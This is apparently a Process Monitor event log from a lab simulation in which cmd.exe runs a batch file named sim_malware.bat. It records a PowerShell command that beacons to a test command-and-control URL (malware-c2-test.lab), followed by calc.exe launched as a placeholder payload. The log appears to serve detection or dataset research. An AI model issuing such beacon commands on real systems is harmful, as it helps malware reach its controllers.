+48:09.9,cmd.exe,2184,CreateFile,C:\Windows\System32\WindowsPowerShell\v1.0,SUCCESS,"Desired Access: Read Data/List Directory, Synchronize, Disposition: Open, Options: Directory, Synchronous IO Non-Alert, Attributes: n/a, ShareMode: Read, Write, Delete, AllocationSize: n/a, OpenResult: Opened"
+48:09.9,cmd.exe,2184,QueryDirectory,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.*,SUCCESS,"FileInformationClass: FileFullDirectoryInformation, Filter: powershell.*, 2: powershell.exe"
+48:09.9,cmd.exe,2184,CloseFile,C:\Windows\System32\WindowsPowerShell\v1.0,SUCCESS,
+48:09.9,cmd.exe,2184,CreateFile,C:\Windows\System32\WindowsPowerShell\v1.0,SUCCESS,"Desired Access: Read Data/List Directory, Synchronize, Disposition: Open, Options: Directory, Synchronous IO Non-Alert, Attributes: n/a, ShareMode: Read, Write, Delete, AllocationSize: n/a, OpenResult: Opened"
+48:09.9,cmd.exe,2184,QueryDirectory,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.COM,NO SUCH FILE,"FileInformationClass: FileFullDirectoryInformation, Filter: powershell.COM"
+48:09.9,cmd.exe,2184,CloseFile,C:\Windows\System32\WindowsPowerShell\v1.0,SUCCESS,
+48:09.9,cmd.exe,2184,CreateFile,C:\Windows\System32\WindowsPowerShell\v1.0,SUCCESS,"Desired Access: Read Data/List Directory, Synchronize, Disposition: Open, Options: Directory, Synchronous IO Non-Alert, Attributes: n/a, ShareMode: Read, Write, Delete, AllocationSize: n/a, OpenResult: Opened"
+48:09.9,cmd.exe,2184,QueryDirectory,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.EXE,SUCCESS,"FileInformationClass: FileFullDirectoryInformation, Filter: powershell.EXE, 2: powershell.exe"
+48:09.9,cmd.exe,2184,CloseFile,C:\Windows\System32\WindowsPowerShell\v1.0,SUCCESS,
+48:09.9,cmd.exe,2184,CreateFile,C:\Dataset,SUCCESS,"Desired Access: Read Attributes, Disposition: Open, Options: Open Reparse Point, Attributes: n/a, ShareMode: Read, Write, Delete, AllocationSize: n/a, OpenResult: Opened"
+48:09.9,cmd.exe,2184,QueryBasicInformationFile,C:\Dataset,SUCCESS,"CreationTime: 10/11/2026 11:12:51 PM, LastAccessTime: 11/12/2026 5:12:30 PM, LastWriteTime: 11/12/2026 5:12:30 PM, ChangeTime: 11/12/2026 5:12:30 PM, FileAttributes: D"
+48:09.9,cmd.exe,2184,CloseFile,C:\Dataset,SUCCESS,
+48:09.9,cmd.exe,2184,CreateFile,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,SUCCESS,"Desired Access: Read Data/List Directory, Execute/Traverse, Read Attributes, Synchronize, Disposition: Open, Options: Synchronous IO Non-Alert, Non-Directory File, Attributes: N, ShareMode: Read, Delete, AllocationSize: n/a, OpenResult: Opened"
+48:09.9,cmd.exe,2184,CreateFileMapping,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,FILE LOCKED WITH ONLY READERS,"SyncType: SyncTypeCreateSection, PageProtection: PAGE_EXECUTE"
+48:09.9,cmd.exe,2184,CreateFileMapping,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,SUCCESS,SyncType: SyncTypeOther
+48:09.9,cmd.exe,2184,RegOpenKey,HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\powershell.exe,NAME NOT FOUND,"Desired Access: Query Value, Enumerate Sub Keys"
+48:09.9,cmd.exe,2184,QuerySecurityFile,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,SUCCESS,Information: Label
+48:09.9,cmd.exe,2184,QuerySecurityFile,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,SUCCESS,"Information: Owner, Group, DACL, SACL, Label, Process Trust Label"
+48:09.9,cmd.exe,2184,QueryNameInformationFile,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,SUCCESS,Name: \Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+48:09.9,cmd.exe,2184,Process Create,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,SUCCESS,"PID: 3112, Command line: powershell  -Command ""Invoke-WebRequest -Uri 'http://malware-c2-test.lab/beacon' -UseBasicParsing"""
+48:09.9,cmd.exe,2184,RegOpenKey,HKCU\Software\Microsoft\Windows\CurrentVersion\Explorer\Shell Folders,SUCCESS,Desired Access: Query Value
+48:09.9,cmd.exe,2184,RegQueryValue,HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\Explorer\Shell Folders\Cache,SUCCESS,"Type: REG_SZ, Length: 112, Data: C:\Users\acer\AppData\Local\Microsoft\Windows\INetCache"
+48:09.9,cmd.exe,2184,RegCloseKey,HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\Explorer\Shell Folders,SUCCESS,
+48:09.9,cmd.exe,2184,RegOpenKey,HKCU\SOFTWARE\Microsoft\Windows NT\CurrentVersion\AppCompatFlags\Layers,NAME NOT FOUND,Desired Access: Query Value
+48:09.9,cmd.exe,2184,QuerySecurityFile,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,SUCCESS,"Information: Owner, Group, DACL, SACL, Label, Process Trust Label"
+48:09.9,cmd.exe,2184,CreateFile,C:\Windows\AppPatch\sysmain.sdb,SUCCESS,"Desired Access: Generic Read, Disposition: Open, Options: Synchronous IO Non-Alert, Non-Directory File, Attributes: N, ShareMode: Read, AllocationSize: n/a, OpenResult: Opened"
+48:09.9,cmd.exe,2184,QueryBasicInformationFile,C:\Windows\AppPatch\sysmain.sdb,SUCCESS,"CreationTime: 11/21/2016 7:42:38 AM, LastAccessTime: 11/21/2016 7:42:39 AM, LastWriteTime: 11/21/2016 7:42:38 AM, ChangeTime: 9/16/2026 10:06:37 AM, FileAttributes: A"
+48:09.9,cmd.exe,2184,CloseFile,C:\Windows\AppPatch\sysmain.sdb,SUCCESS,
+48:09.9,cmd.exe,2184,CreateFile,C:\Windows\AppPatch\apppatch64\sysmain.sdb,SUCCESS,"Desired Access: Generic Read, Disposition: Open, Options: Synchronous IO Non-Alert, Non-Directory File, Attributes: N, ShareMode: Read, AllocationSize: n/a, OpenResult: Opened"
+48:09.9,cmd.exe,2184,QueryBasicInformationFile,C:\Windows\AppPatch\apppatch64\sysmain.sdb,SUCCESS,"CreationTime: 11/21/2016 7:42:51 AM, LastAccessTime: 11/21/2016 7:42:52 AM, LastWriteTime: 11/21/2016 7:42:51 AM, ChangeTime: 9/16/2026 10:06:36 AM, FileAttributes: A"
+48:09.9,cmd.exe,2184,CloseFile,C:\Windows\AppPatch\apppatch64\sysmain.sdb,SUCCESS,
+48:09.9,cmd.exe,2184,QueryBasicInformationFile,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,SUCCESS,"CreationTime: 11/21/2016 7:42:45 AM, LastAccessTime: 11/21/2016 7:42:46 AM, LastWriteTime: 11/21/2016 7:42:45 AM, ChangeTime: 9/16/2026 10:07:07 AM, FileAttributes: A"
+48:09.9,cmd.exe,2184,RegOpenKey,HKLM\Software\Microsoft\Windows\CurrentVersion\SideBySide,SUCCESS,Desired Access: Read
+48:09.9,cmd.exe,2184,RegQueryValue,HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\SideBySide\PreferExternalManifest,NAME NOT FOUND,Length: 20
+48:09.9,cmd.exe,2184,RegCloseKey,HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\SideBySide,SUCCESS,
+48:09.9,cmd.exe,2184,RegQueryValue,HKLM\System\CurrentControlSet\Control\{7746D80F-97E0-4E26-9543-26B41FC22F79}\{59AEE675-B203-4D61-9A1F-04518A20F359}\4B00650072006E0065006C002D004F006E00650043006F00720065002D00440065007600690063006500460061006D0069006C007900490044000000,NAME NOT FOUND,Length: 0
+48:09.9,cmd.exe,2184,CloseFile,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,SUCCESS,
+48:13.3,cmd.exe,2184,CreateFile,C:\Dataset\sim_malware.bat,SUCCESS,"Desired Access: Generic Read, Disposition: Open, Options: Synchronous IO Non-Alert, Non-Directory File, Disallow Exclusive, Attributes: N, ShareMode: Read, Write, AllocationSize: n/a, OpenResult: Opened"
+48:13.3,cmd.exe,2184,ReadFile,C:\Dataset\sim_malware.bat,SUCCESS,"Offset: 332, Length: 32, Priority: Normal"
+48:13.3,cmd.exe,2184,CloseFile,C:\Dataset\sim_malware.bat,SUCCESS,
+48:13.3,cmd.exe,2184,CreateFile,C:\Dataset,SUCCESS,"Desired Access: Read Data/List Directory, Synchronize, Disposition: Open, Options: Directory, Synchronous IO Non-Alert, Attributes: n/a, ShareMode: Read, Write, Delete, AllocationSize: n/a, OpenResult: Opened"
+48:13.3,cmd.exe,2184,QueryDirectory,C:\Dataset\calc.exe,SUCCESS,"FileInformationClass: FileFullDirectoryInformation, Filter: calc.exe, 2: calc.exe"
+48:13.3,cmd.exe,2184,CloseFile,C:\Dataset,SUCCESS,
+48:13.3,cmd.exe,2184,CreateFile,C:\Dataset\calc.exe,SUCCESS,"Desired Access: Read Data/List Directory, Execute/Traverse, Read Attributes, Synchronize, Disposition: Open, Options: Synchronous IO Non-Alert, Non-Directory File, Attributes: N, ShareMode: Read, Delete, AllocationSize: n/a, OpenResult: Opened"
+48:13.3,cmd.exe,2184,CreateFileMapping,C:\Dataset\calc.exe,FILE LOCKED WITH ONLY READERS,"SyncType: SyncTypeCreateSection, PageProtection: PAGE_EXECUTE"
+48:13.3,cmd.exe,2184,CreateFileMapping,C:\Dataset\calc.exe,SUCCESS,SyncType: SyncTypeOther
+48:13.3,cmd.exe,2184,RegOpenKey,HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\calc.exe,NAME NOT FOUND,"Desired Access: Query Value, Enumerate Sub Keys"
+48:13.3,cmd.exe,2184,QuerySecurityFile,C:\Dataset\calc.exe,SUCCESS,Information: Label
+48:13.3,cmd.exe,2184,QuerySecurityFile,C:\Dataset\calc.exe,SUCCESS,"Information: Owner, Group, DACL, SACL, Label, Process Trust Label"
+48:13.3,cmd.exe,2184,QueryNameInformationFile,C:\Dataset\calc.exe,SUCCESS,Name: \Dataset\calc.exe
+48:13.3,cmd.exe,2184,Process Create,C:\Dataset\calc.exe,SUCCESS,"PID: 404, Command line: ""C:\Dataset\calc.exe"" "
+48:13.3,cmd.exe,2184,RegOpenKey,HKCU\Software\Microsoft\Windows\CurrentVersion\Explorer\Shell Folders,SUCCESS,Desired Access: Query Value
+48:13.3,cmd.exe,2184,RegQueryValue,HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\Explorer\Shell Folders\Cache,SUCCESS,"Type: REG_SZ, Length: 112, Data: C:\Users\acer\AppData\Local\Microsoft\Windows\INetCache"
+48:13.3,cmd.exe,2184,RegCloseKey,HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\Explorer\Shell Folders,SUCCESS,
+48:13.3,cmd.exe,2184,RegOpenKey,HKCU\SOFTWARE\Microsoft\Windows NT\CurrentVersion\AppCompatFlags\Layers,NAME NOT FOUND,Desired Access: Query Value
+48:13.3,cmd.exe,2184,QuerySecurityFile,C:\Dataset\calc.exe,SUCCESS,"Information: Owner, Group, DACL, SACL, Label, Process Trust Label"
+48:13.3,cmd.exe,2184,CreateFile,C:\Windows\AppPatch\sysmain.sdb,SUCCESS,"Desired Access: Generic Read, Disposition: Open, Options: Synchronous IO Non-Alert, Non-Directory File, Attributes: N, ShareMode: Read, AllocationSize: n/a, OpenResult: Opened"
+48:13.3,cmd.exe,2184,QueryBasicInformationFile,C:\Windows\AppPatch\sysmain.sdb,SUCCESS,"CreationTime: 11/21/2016 7:42:38 AM, LastAccessTime: 11/21/2016 7:42:39 AM, LastWriteTime: 11/21/2016 7:42:38 AM, ChangeTime: 9/16/2026 10:06:37 AM, FileAttributes: A"
+48:13.3,cmd.exe,2184,CloseFile,C:\Windows\AppPatch\sysmain.sdb,SUCCESS,
+48:13.3,cmd.exe,2184,CreateFile,C:\Windows\AppPatch\apppatch64\sysmain.sdb,SUCCESS,"Desired Access: Generic Read, Disposition: Open, Options: Synchronous IO Non-Alert, Non-Directory File, Attributes: N, ShareMode: Read, AllocationSize: n/a, OpenResult: Opened"
+48:13.3,cmd.exe,2184,QueryBasicInformationFile,C:\Windows\AppPatch\apppatch64\sysmain.sdb,SUCCESS,"CreationTime: 11/21/2016 7:42:51 AM, LastAccessTime: 11/21/2016 7:42:52 AM, LastWriteTime: 11/21/2016 7:42:51 AM, ChangeTime: 9/16/2026 10:06:36 AM, FileAttributes: A"
+48:13.3,cmd.exe,2184,CloseFile,C:\Windows\AppPatch\apppatch64\sysmain.sdb,SUCCESS,
+48:13.3,cmd.exe,2184,QueryBasicInformationFile,C:\Dataset\calc.exe,SUCCESS,"CreationTime: 10/12/2026 3:02:52 PM, LastAccessTime: 10/12/2026 3:02:52 PM, LastWriteTime: 7/16/2016 8:18:56 PM, ChangeTime: 9/16/2026 10:07:30 AM, FileAttributes: A"
+48:13.3,cmd.exe,2184,RegOpenKey,HKLM\Software\Microsoft\Windows\CurrentVersion\SideBySide,SUCCESS,Desired Access: Read
+48:13.3,cmd.exe,2184,RegQueryValue,HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\SideBySide\PreferExternalManifest,NAME NOT FOUND,Length: 20
+48:13.3,cmd.exe,2184,RegCloseKey,HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\SideBySide,SUCCESS,
+48:13.3,cmd.exe,2184,RegQueryValue,HKLM\System\CurrentControlSet\Control\{7746D80F-97E0-4E26-9543-26B41FC22F79}\{59AEE675-B203-4D61-9A1F-04518A20F359}\4B00650072006E0065006C002D004F006E00650043006F00720065002D00440065007600690063006500460061006D0069006C007900490044000000,NAME NOT FOUND,Length: 0
+48:13.3,cmd.exe,2184,CloseFile,C:\Dataset\calc.exe,SUCCESS,
+48:13.3,cmd.exe,2184,CreateFile,C:\Dataset\sim_malware.bat,SUCCESS,"Desired Access: Generic Read, Disposition: Open, Options: Synchronous IO Non-Alert, Non-Directory File, Disallow Exclusive, Attributes: N, ShareMode: Read, Write, AllocationSize: n/a, OpenResult: Opened"
+48:13.3,cmd.exe,2184,ReadFile,C:\Dataset\sim_malware.bat,END OF FILE,"Offset: 364, Length: 8,191, Priority: Normal"
+48:13.3,cmd.exe,2184,QueryStandardInformationFile,C:\Dataset\sim_malware.bat,SUCCESS,"AllocationSize: 368, EndOfFile: 364, NumberOfLinks: 1, DeletePending: False, Directory: False"
+48:13.3,cmd.exe,2184,ReadFile,C:\Dataset\sim_malware.bat,END OF FILE,"Offset: 364, Length: 8,191, Priority: Normal"
+48:13.3,cmd.exe,2184,QueryStandardInformationFile,C:\Dataset\sim_malware.bat,SUCCESS,"AllocationSize: 368, EndOfFile: 364, NumberOfLinks: 1, DeletePending: False, Directory: False"
+48:13.3,cmd.exe,2184,CloseFile,C:\Dataset\sim_malware.bat,SUCCESS,
+48:13.3,cmd.exe,2184,Thread Exit,,SUCCESS,"Thread ID: 2892, User Time: 0.0000000, Kernel Time: 0.0000000"
+48:13.3,cmd.exe,2184,Thread Exit,,SUCCESS,"Thread ID: 5008, User Time: 0.0000000, Kernel Time: 0.0156250"
+48:13.3,cmd.exe,2184,Thread Exit,,SUCCESS,"Thread ID: 4000, User Time: 0.0000000, Kernel Time: 0.0000000"
+48:13.3,cmd.exe,2184,Process Exit,,SUCCESS,"Exit Status: 0, User Time: 0.0000000 seconds, Kernel Time: 0.0156250 seconds, Private Bytes: 3,870,720, Peak Private Bytes: 3,870,720, Working Set: 3,489,792, Peak Working Set: 3,489,792"
+48:13.3,cmd.exe,2184,CloseFile,C:\Dataset,SUCCESS,
+48:13.3,cmd.exe,2184,RegCloseKey,HKLM\System\CurrentControlSet\Control\Nls\Sorting\Versions,SUCCESS,
+48:13.3,cmd.exe,2184,RegCloseKey,HKCU,SUCCESS,
+48:13.3,cmd.exe,2184,RegCloseKey,HKLM,SUCCESS,
+48:13.3,cmd.exe,2184,RegCloseKey,HKLM\System\CurrentControlSet\Control\Nls\Locale,SUCCESS,
+48:13.3,cmd.exe,2184,RegCloseKey,HKLM\System\CurrentControlSet\Control\Nls\Locale\Alternate Sorts,SUCCESS,
+48:13.3,cmd.exe,2184,RegCloseKey,HKLM\System\CurrentControlSet\Control\Nls\Language Groups,SUCCESS,
+48:13.3,cmd.exe,2184,RegCloseKey,HKLM\System\CurrentControlSet\Control\Nls\Sorting\Ids,SUCCESS,
+48:13.3,cmd.exe,2184,RegCloseKey,HKCU\SOFTWARE\Microsoft\Windows NT\CurrentVersion,SUCCESS,
